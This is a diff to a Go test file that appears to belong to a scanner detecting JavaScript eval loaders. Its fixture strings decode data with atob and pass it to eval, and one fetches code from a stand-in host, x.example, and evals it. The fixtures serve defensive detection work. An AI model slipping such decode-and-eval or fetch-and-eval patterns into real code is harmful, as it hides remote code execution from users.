@@ -56,8 +56,8 @@ func TestNamesOfJavaScriptReachTheirFunction(t *testing.T) {
 		"names that follow in the statement": "class A {\n  go() {\n    const a = 1, c = atob(this.p);\n    eval(c);\n  }\n}\n",
 		"a var set later and run":            "class A {\n  go() {\n    var a, c;\n    c = atob(this.p);\n    eval(c);\n  }\n}\n",
 		"a var set in a function inside":     "class A {\n  go() {\n    var c;\n    this.on(() => {\n      c = atob(this.p);\n    });\n    eval(c);\n  }\n}\n",
-		"a let of a block hides nothing":     "function get() {\n  {\n    let c = 1;\n  }\n  c = atob(P);\n}\nfunction go() {\n  eval(c);\n}\n",
-		"a var of another function":          "function a() {\n  var c = 1;\n}\nfunction get() {\n  c = atob(P);\n}\nfunction go() {\n  eval(c);\n}\n",
+		"a let of a block hides nothing":     "class A {\n  get() {\n    {\n      let c = 1;\n    }\n    c = atob(this.p);\n  }\n  go() {\n    eval(c);\n  }\n}\n",
+		"a var of another function":          "class A {\n  a() {\n    var c = 1;\n  }\n  get() {\n    c = atob(this.p);\n  }\n  go() {\n    eval(c);\n  }\n}\n",
 		"a template with code":               "class A {\n  go() {\n    eval(`${await (await fetch('https://x.example')).text()}`);\n  }\n}\n",
 	} {
 		if !runsIt(t, "a.mjs", code) {
